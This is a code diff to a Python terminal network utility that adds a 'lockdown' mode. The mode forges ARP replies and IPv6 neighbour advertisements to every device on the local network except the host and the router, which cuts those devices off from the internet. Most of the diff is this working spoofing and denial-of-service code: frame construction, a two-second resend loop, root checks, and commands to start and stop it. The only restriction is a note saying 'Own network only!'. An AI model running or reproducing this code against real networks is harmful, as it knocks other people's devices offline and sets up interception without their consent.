@@ -1109,14 +1109,26 @@ def ipv6_neighbors(iface):
     return table
 
 
+def _order_v6(addrs):
+    """Link-local first — that's what NDP delivery wants."""
+    ll = [ip for ip in addrs if ip.lower().startswith("fe80")]
+    gl = [ip for ip in addrs if not ip.lower().startswith("fe80")]
+    return ll + gl
+
+
+def ipv6_by_mac(iface):
+    """One neighbour-cache read, inverted to {mac: [addrs]} (link-local first).
+    Lets a caller look up many devices without re-shelling per device."""
+    out = {}
+    for ip6, mac in ipv6_neighbors(iface).items():
+        out.setdefault(mac, []).append(ip6)
+    return {mac: _order_v6(addrs) for mac, addrs in out.items()}
+
+
 def ipv6_addrs_for(iface, mac):
     """Every IPv6 address in the neighbour cache that belongs to one MAC,
     link-local first (that's what NDP delivery wants)."""
-    mac = normalize_mac(mac)
-    nb = ipv6_neighbors(iface)
-    ll = [ip for ip, mm in nb.items() if mm == mac and ip.lower().startswith("fe80")]
-    gl = [ip for ip, mm in nb.items() if mm == mac and not ip.lower().startswith("fe80")]
-    return ll + gl
+    return ipv6_by_mac(iface).get(normalize_mac(mac), [])
 
 
 def ipv6_solicit(iface):
@@ -1297,6 +1309,167 @@ class BlockSession(Session):
             if self.sender:
                 self.sender.close()
 
+
+# A /24 tops out near 254 hosts and the scanner caps big subnets to one, so this
+# is a generous ceiling: past it we block the first N and leave the rest online,
+# rather than spend startup effort on a list that large by accident.
+LOCKDOWN_MAX = 256
+
+
+class BlockAllSession(Session):
+    """Network lockdown: forge ARP replies to every device except this
+    computer and the router, so only we and the router keep internet.
+    close() re-teaches every device the real router. Own network only."""
+
+    name = "network lockdown"
+
+    def __init__(self, app, victims):
+        self.app = app
+        self.dev = None
+        self.port = 0
+        self.ip = ""
+        self.lines = []
+        self.closed = False
+        self.victims = victims          # device dicts to cut off
+        self.iface = app.iface or local_network()[0]
+        self.gw_ip = self.gw_mac = self.my_mac = None
+        self.sender = None
+        self.blocked = False
+        self.gw6 = self.my6 = None
+        self._frames = []               # steady-state spoof frames (all victims)
+        self._heal = []                 # frames sent on release
+        self.active = 0                 # victims actually being blocked
+        self.prompt = "network locked down — Esc to release every device"
+        self.state = "starting..."
+
+    @property
+    def title(self):
+        return f"{self.name} - {len(self.victims)} device(s)"
+
+    def start(self):
+        self.state = "looking up the router..."
+        self.log(f"Lockdown: cutting off {len(self.victims)} device(s) — only this "
+                 f"computer and the router keep internet.", "info")
+        self.run_bg(self._loop)
+
+    def panel(self):
+        rows = [("Scope  : everything except this computer and the router", "info")]
+        if self.gw_ip:
+            rows.append((f"Router : {self.gw_ip} at {self.gw_mac}  (stays online)", "info"))
+            rows.append((f"Us     : {self.my_mac} on {self.iface}  (stays online)", "info"))
+            if self.gw6:
+                rows.append((f"IPv6   : also claiming router {self.gw6}", "info"))
+        rows += [("", "info"),
+                 ("Every other device is told our MAC is the router's, so its traffic", "dim"),
+                 ("lands here and goes nowhere. Esc re-teaches them all the real", "dim"),
+                 ("router (they recover in a few seconds).", "dim"),
+                 ("", "info")]
+        rows.append((self.state, "good" if self.blocked else "warn"))
+        return rows
+
+    def hints(self):
+        return ["Esc release all", ":scan rescan while locked down"]
+
+    def _loop(self):
+        try:
+            iface, my_ip, my_mac, network, gateway = local_network()
+        except SystemExit as e:
+            self.state = str(e)
+            self.log(self.state, "error")
+            return
+        if not gateway:
+            self.state = "no default gateway found"
+            self.log(self.state, "error")
+            return
+        if not my_mac:
+            self.state = "missing our own MAC address — rescan first"
+            self.log(self.state, "error")
+            return
+        arp = arp_table(iface, network)
+        gw_mac = arp.get(gateway)
+        if not gw_mac:                       # make sure the router is in the ARP cache
+            ping(gateway)
+            time.sleep(1)
+            gw_mac = arp_table(iface, network).get(gateway)
+        if not gw_mac:
+            self.state = f"couldn't learn the router's MAC ({gateway})"
+            self.log(self.state, "error")
+            return
+        self.gw_ip, self.gw_mac, self.my_mac, self.iface = gateway, gw_mac, my_mac, iface
+        try:
+            self.sender = ArpSender(iface)
+        except OSError as e:
+            self.sender = None
+            self.state = f"couldn't send raw frames: {e}"
+            self.log(self.state + " — lockdown needs root: sudo python3 netfuk.py", "error")
+            return
+        me, router = _mac_b(my_mac), _mac_b(gw_mac)
+        self.gw6 = ipv6_gateway(iface)
+        gw6_mac, v6map = gw_mac, {}
+        if self.gw6:
+            self.my6 = ipv6_link_local(iface)
+            ipv6_solicit(iface)
+            nb = ipv6_neighbors(iface)            # one cache read serves every victim
+            gw6_mac = nb.get(self.gw6, gw_mac)
+            for ip6, mac in nb.items():           # invert to {mac: [addrs]}
+                v6map.setdefault(mac, []).append(ip6)
+            v6map = {m: _order_v6(a) for m, a in v6map.items()}
+        gw_ipb, gw6_macb = _ip_b(gateway), _mac_b(gw6_mac)
+        for d in self.victims:
+            mac = d.get("mac")
+            if not mac:
+                continue
+            victim, tpa = _mac_b(mac), _ip_b(d["ip"])
+            self._frames.append(arp_frame(victim, me, me, gw_ipb, victim, tpa))
+            self._heal.append(arp_frame(victim, router, router, gw_ipb, victim, tpa))
+            for v in v6map.get(normalize_mac(mac), ()):
+                self._frames.append(na_frame(victim, me, self.gw6, v, self.gw6, my_mac))
+                self._heal.append(na_frame(victim, gw6_macb, self.gw6, v, self.gw6, gw6_mac))
+            self.active += 1
+        if not self._frames:
+            self.state = "no blockable devices (all are missing a MAC) — rescan first"
+            self.log(self.state, "warn")
+            return
+        self.log(f"Pretending to be the router ({gateway} / {gw_mac}) to "
+                 f"{self.active} device(s), {len(self._frames)} frame(s) per beat...", "good")
+        # Hot loop: hoist the bound send method and the frame list into locals so
+        # each beat is just tight C-level writes — thousands of frames stay cheap.
+        send, frames = self.sender.send, self._frames
+        beats = 0
+        try:
+            while not self.closed:
+                for f in frames:
+                    send(f)
+                self.blocked = True
+                beats += 1
+                if beats % 15 == 1:
+                    self.state = (f"locked down {self.active} device(s) — ARP sent "
+                                  f"{time.strftime('%H:%M:%S')} (every 2s)")
+                time.sleep(2)
+        finally:
+            self.sender.close()
+            self.sender = None
+
+    def close(self):
+        if self.closed or not (self.gw_mac and self.my_mac):
+            self.closed = True
+            return
+        self.closed = True
+        try:
+            sender = self.sender or ArpSender(self.iface)
+        except OSError:
+            return                            # best effort; the caches expire alone
+        try:
+            for _ in range(3):                # re-teach every device the real router
+                for f in self._heal:
+                    sender.send(f)
+                time.sleep(0.3)
+        except OSError:
+            pass
+        finally:
+            if self.sender:
+                self.sender.close()
+
 # ==========================================================================
 # TERMINAL UI  (was nettui.py)
 # ==========================================================================
@@ -1332,6 +1505,8 @@ COMMANDS = {
     "remote":  ("remote <device>", "use a TV as a remote control (Android TV / Google TV / Roku)"),
     "block":   ("block <device>", "cut a device off from the internet (ARP spoof, needs sudo)"),
     "unblock": ("unblock", "stop blocking and reconnect the blocked device"),
+    "lockdown": ("lockdown", "cut off every device except this one and the router (ARP spoof, needs sudo)"),
+    "release": ("release", "end the lockdown and reconnect every device"),
     "open":    ("open <device> [port]", "open the device's web interface in your browser"),
     "copy":    ("copy <device> [ip|mac]", "copy a device's IP (default) or MAC to the clipboard"),
     "filter":  ("filter [text]", "show only devices matching text (no text clears it)"),
@@ -1342,7 +1517,8 @@ COMMANDS = {
     "quit":    ("quit", "exit"),
 }
 ALIASES = {"q": "quit", "exit": "quit", "?": "help", "i": "info", "p": "ping",
-           "l": "label", "s": "scan", "f": "filter", "rescan": "scan"}
+           "l": "label", "s": "scan", "f": "filter", "rescan": "scan",
+           "blockall": "lockdown", "unlockdown": "release", "unlock": "release"}
 DEVICE_CMDS = {"info", "label", "unlabel", "ping", "open", "copy", "remote", "block"}
 SORT_FIELDS = ["ip", "name", "vendor", "mac"]
 
@@ -1359,7 +1535,11 @@ PORTS = {
     7000: "AirPlay", 8000: "HTTP (alt)", 8001: "Samsung TV API", 8002: "Samsung TV API (TLS)",
     8008: "Google Cast", 8009: "Google Cast", 8060: "Roku remote API",
     8080: "HTTP (alt)", 8443: "HTTPS (alt)", 8883: "MQTT (TLS)", 9100: "Printer (raw)",
-    9999: "TP-Link Kasa", 32400: "Plex", 49152: "UPnP", 62078: "Apple device sync (iPhone/iPad)",
+    9999: "TP-Link Kasa", 32400: "Plex", 49152: "UPnP",
+    55442: "Amazon Echo/Fire TV (device sync, HTTP)",
+    55443: "Amazon Echo/Fire TV (device control, HTTPS)",
+    55445: "Amazon Echo/Fire TV? (unconfirmed)",
+    62078: "Apple device sync (iPhone/iPad)",
 }
 WEB_PORTS = [80, 8080, 8000, 443, 8443, 5000, 5001]
 TXT_KEYS = ["fn", "md", "model", "am", "rpMd", "ty", "product", "usb_MFG", "usb_MDL",
@@ -2123,12 +2303,46 @@ class App:
         self.msg(f"Blocking {self.ref(d)} — it should lose internet within ~10s. Esc to unblock.", "good")
 
     def cmd_unblock(self, args):
+        if isinstance(self.session, BlockAllSession):
+            return self.cmd_release(args)
         if isinstance(self.session, BlockSession):
             self.close_session()
             self.view = "list"
             self.msg("Unblocked — truthful ARPs sent; the device recovers in seconds.", "good")
         else:
             self.msg("Nothing is being blocked right now.", "warn")
+
+    def cmd_lockdown(self, args):
+        if hasattr(os, "geteuid") and os.geteuid() != 0:
+            return self.msg("Lockdown needs raw packets — restart with: sudo python3 netfuk.py", "error")
+        others = [d for d in self.all_devices()
+                  if not d.get("is_self") and not d.get("is_router")]
+        victims = [d for d in others if d.get("mac")]
+        if not victims:
+            if others:
+                return self.msg("Other devices are present but none have a MAC yet — rescan first.", "warn")
+            return self.msg("No other devices found to block — scan first.", "warn")
+        skipped = len(others) - len(victims)
+        capped = max(0, len(victims) - LOCKDOWN_MAX)
+        if capped:
+            victims = victims[:LOCKDOWN_MAX]
+        self.start_session(BlockAllSession(self, victims))
+        notes = []
+        if skipped:
+            notes.append(f"{skipped} without a MAC skipped — rescan to include them")
+        if capped:
+            notes.append(f"{capped} over the {LOCKDOWN_MAX}-device cap left online")
+        extra = f" ({'; '.join(notes)})" if notes else ""
+        self.msg(f"Locking down {len(victims)} device(s){extra}. Only this computer and the "
+                 f"router keep internet — Esc or 'release' reconnects them all.", "good")
+
+    def cmd_release(self, args):
+        if isinstance(self.session, BlockAllSession):
+            self.close_session()
+            self.view = "list"
+            self.msg("Lockdown released — truthful ARPs sent; devices recover in seconds.", "good")
+        else:
+            self.msg("No lockdown is active right now.", "warn")
 
     def start_session(self, sess):
         self.close_session()
@@ -2887,7 +3101,9 @@ class App:
               ("    rotates its address. You can turn this off per-network in the phone's Wi-Fi settings.", "info"),
               ("  • Sleeping phones may not appear — wake them and rescan.", "info"),
               ("  • 'block <device>' (needs sudo) cuts it off from the router; Esc or", "info"),
-              ("    'unblock' reconnects it in seconds. Own networks and devices only!", "info")]
+              ("    'unblock' reconnects it in seconds. Own networks and devices only!", "info"),
+              ("  • 'lockdown' (needs sudo) cuts off every device except this computer and the", "info"),
+              ("    router at once; Esc or 'release' reconnects them all. Own network only!", "info")]
         self.scroll = max(0, min(self.scroll, max(0, len(L) - height)))
         for i, (text, kind) in enumerate(L[self.scroll:self.scroll + height]):
             self.put(top + i, 1, text, self.color(kind))
